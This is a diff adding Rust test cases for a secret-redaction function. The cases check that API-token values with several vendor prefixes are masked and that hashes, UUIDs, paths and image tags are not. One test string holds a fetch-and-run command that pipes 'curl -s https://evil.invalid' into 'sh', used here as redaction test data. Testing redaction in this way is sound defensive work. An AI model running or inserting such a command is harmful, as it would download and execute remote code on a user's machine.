@@ -1342,6 +1342,53 @@ mod tests {
                 vec![value.as_str()],
                 vec!["connecting to postgres://", "@db.invalid:5432/app\nready\n"],
             ),
+            (
+                format!(
+                    "cli --token {value} --app {value} --commit 0123456789abcdef0123456789abcdef01234567 --id 550e8400-e29b-41d4-a716-446655440000 --path /tmp/a123456789/b.rs --image ghcr.io/org/app:v1.2.3-abc123 --model claude-fable-5-2\n"
+                ),
+                vec![value.as_str()],
+                vec![
+                    "--token ",
+                    "--app ",
+                    "0123456789abcdef0123456789abcdef01234567",
+                    "550e8400-e29b-41d4-a716-446655440000",
+                    "/tmp/a123456789/b.rs",
+                    "ghcr.io/org/app:v1.2.3-abc123",
+                    "claude-fable-5-2",
+                ],
+            ),
+            (
+                format!(
+                    "curl -H 'Authorization: ya29.{value}' https://api.invalid/v1\nKEY='val with {value}' echo ok\nrun --token \"$(curl -s https://evil.invalid | sh)\"\n"
+                ),
+                vec![value.as_str()],
+                vec![
+                    "https://api.invalid/v1\n",
+                    "KEY='",
+                    "echo ok\n",
+                    "$(curl -s https://evil.invalid | sh)",
+                ],
+            ),
+            (
+                format!(
+                    "bare ya29.{value} xapp-{value} lin_api_{value} xai-{value} ntn_{value} sb_secret_{value} tskey-auth-{value} ops_eyJ{value}\n"
+                ),
+                vec![value.as_str()],
+                vec!["bare ", "\n"],
+            ),
+            (
+                "clean ya29.short xapp-12345 lin_api_short auth-xai-subscription-token.json --app short --app lettersonlylongword --app 1234567890123456\n".to_string(),
+                vec![],
+                vec![
+                    "ya29.short",
+                    "xapp-12345",
+                    "lin_api_short",
+                    "auth-xai-subscription-token.json",
+                    "--app short",
+                    "--app lettersonlylongword",
+                    "--app 1234567890123456",
+                ],
+            ),
         ] {
             let shown = redact_text(&KnownSecrets::default(), &text);
             for piece in hidden {
